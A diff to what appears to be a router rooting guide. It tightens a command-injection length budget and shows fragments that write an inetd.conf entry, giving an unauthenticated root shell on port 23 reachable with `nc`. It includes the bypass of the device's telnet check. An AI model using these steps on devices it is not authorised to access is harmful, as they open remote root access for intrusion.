@@ -173,17 +173,19 @@ sh /tmp/x                               # run
 Space frags: `echo -n A B>/tmp/0` yields `"A B"` (A and B each a single non-digit char), then `cat /tmp/0>>/tmp/x`.
 Every injected command stays ≤18 chars — script length is unbounded.
 
+The target path counts against that budget too: the widest line is `echo -n FF>>` plus the path, so paths are limited to 6 chars (`/tmp/x` uses all of it). A longer path is rejected locally instead of failing halfway through a write.
+
 ### 5. Temporary shell via inetd (debug only)
 
 Bare `telnetd` exits on the `nvram get telnet_en` / `bdata get telnet_en` check; the official `set_telnet` API is gated by `apps.telnet`. inetd does not check:
 
 ```sh
 # script content (written via fragments)
-cp /tmp/ii /etc/inetd.conf
+cp /tmp/i /etc/inetd.conf
 inetd
 ```
 
-`/tmp/ii` = `23 stream tcp nowait root /bin/sh sh`. Then `nc <ip> 23` → unauthenticated root shell. **Debug channel only — it dies with the ramfs on reboot, must not go into persistence, and gets closed in step 7 once SSH answers.**
+`/tmp/i` = `23 stream tcp nowait root /bin/sh sh`. Then `nc <ip> 23` → unauthenticated root shell. **Debug channel only — it dies with the ramfs on reboot, must not go into persistence, and gets closed in step 7 once SSH answers.**
 
 ### 6. SSH: key-only dropbear
 
